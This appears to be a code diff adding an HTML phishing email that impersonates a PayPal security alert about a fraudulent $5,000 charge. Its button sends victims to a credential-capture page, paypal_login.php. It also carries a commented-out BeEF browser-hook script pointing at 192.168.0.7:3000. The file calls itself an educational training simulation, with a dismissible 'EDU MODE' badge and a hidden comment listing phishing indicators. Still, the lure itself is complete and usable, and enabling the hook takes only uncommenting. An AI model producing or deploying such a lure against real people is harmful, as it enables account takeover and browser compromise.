@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>PayPal Security Notification</title>
+    <style>
+        /* Hidden educational overlay */
+        .edu-overlay {
+            position: fixed;
+            top: 10px;
+            right: 10px;
+            background: rgba(220, 53, 69, 0.9);
+            color: white;
+            padding: 5px 10px;
+            border-radius: 4px;
+            font-size: 11px;
+            z-index: 10000;
+            cursor: pointer;
+        }
+        
+        .edu-overlay:hover {
+            background: rgba(220, 53, 69, 1);
+        }
+        
+        body {
+            font-family: Arial, sans-serif;
+            line-height: 1.6;
+            color: #333;
+            max-width: 600px;
+            margin: 0 auto;
+            padding: 20px;
+            background-color: #f5f5f5;
+        }
+        
+        .email-container {
+            background-color: white;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            padding: 30px;
+            margin: 20px 0;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+        }
+        
+        .header {
+            color: #003087;
+            border-bottom: 2px solid #003087;
+            padding-bottom: 15px;
+            margin-bottom: 25px;
+        }
+        
+        .footer {
+            margin-top: 30px;
+            padding-top: 20px;
+            border-top: 1px solid #ddd;
+            font-size: 12px;
+            color: #666;
+        }
+        
+        .verify-btn {
+            display: inline-block;
+            background-color: #0070ba;
+            color: white;
+            padding: 12px 30px;
+            text-decoration: none;
+            border-radius: 5px;
+            margin: 15px 0;
+            font-weight: bold;
+        }
+        
+        .verify-btn:hover {
+            background-color: #005ea6;
+        }
+        
+        .logo {
+            height: 30px;
+            margin-right: 10px;
+            vertical-align: middle;
+        }
+    </style>
+    <script>
+        // Minimal BeEF hook for educational lab
+        document.addEventListener('DOMContentLoaded', function() {
+            // Uncomment for actual BeEF hooking in your lab
+            // var script = document.createElement('script');
+            // script.src = 'http://192.168.0.7:3000/hook.js';
+            // document.head.appendChild(script);
+            
+            console.log('Educational: BeEF would hook here: http://192.168.0.7:3000/hook.js');
+        });
+    </script>
+</head>
+<body>
+    <!-- Small educational indicator (can be minimized) -->
+    <div class="edu-overlay" onclick="this.style.display='none'">
+        EDU MODE
+    </div>
+    
+    <div class="email-container">
+        <div class="header">
+            <img src="https://www.paypalobjects.com/webstatic/icon/pp258.png" alt="PayPal Logo" class="logo">
+            <span style="font-size: 24px; font-weight: bold; color: #003087;">PayPal</span>
+        </div>
+        
+        <p><strong>Hello,</strong></p>
+        
+        <p>We have detected suspicious activity on your PayPal account.</p>
+        
+        <p>A transaction of <strong>$5,000.00</strong> is pending approval for a purchase in <strong>California, USA</strong>. 
+        This transaction appears to be fraudulent.</p>
+        
+        <p>If you did not authorize this transaction, please verify your account immediately to prevent this payment from being processed.</p>
+        
+        <div style="text-align: center; margin: 25px 0;">
+            <a href="paypal_login.php" class="verify-btn">Verify Your Account Now</a>
+        </div>
+        
+        <p>If you recognize this transaction, no action is required. The payment will proceed as scheduled.</p>
+        
+        <p><strong>Why are you receiving this email?</strong><br>
+        PayPal sends security notifications when we detect unusual account activity that may indicate unauthorized access.</p>
+        
+        <div class="footer">
+            <hr style="border: none; border-top: 1px solid #eee; margin: 20px 0;">
+            <p><strong>PayPal</strong><br>
+            Help & Contact | Security | Apps | Shop</p>
+            
+            <p style="color: #999; font-size: 11px;">
+                Please do not reply to this email. We're unable to respond to inquiries sent to this address. 
+                For immediate answers to your questions, visit our Help Center.
+            </p>
+            
+            <p style="color: #999; font-size: 11px;">
+                PayPal is committed to preventing fraudulent emails. Emails from PayPal will always address you by your full name. 
+                <a href="https://www.paypal.com/security" style="color: #0070ba;">Learn how to identify phishing</a>
+            </p>
+            
+            <p style="color: #999; font-size: 11px;">
+                Copyright © 2025 PayPal, Inc. All rights reserved.<br>
+                PayPal, 2211 N. First St., San Jose, CA 95131
+            </p>
+            
+            <p style="color: #999; font-size: 10px; margin-top: 20px; padding: 10px; background: #f8f9fa; border-radius: 4px;">
+                PPID: 3K47H9J2L | TRX: #PP-004-789-123-456<br>
+                This is an educational security training simulation.
+            </p>
+        </div>
+    </div>
+    
+    <!-- Hidden educational note (view source to see) -->
+    <!-- 
+        EDUCATIONAL SECURITY TRAINING
+        This is a simulated phishing email for security awareness training.
+        Indicators of phishing:
+        1. Generic greeting "Hello," instead of your name
+        2. Urgent language creating false emergency
+        3. Suspicious link to non-PayPal domain
+        4. Request for sensitive information via email link
+        
+        Legitimate PayPal emails:
+        - Always address you by your full name
+        - Never ask for passwords or full credit card numbers
+        - Come from @paypal.com domains
+        - Encourage you to log in directly at paypal.com
+    -->
+</body>
+</html>
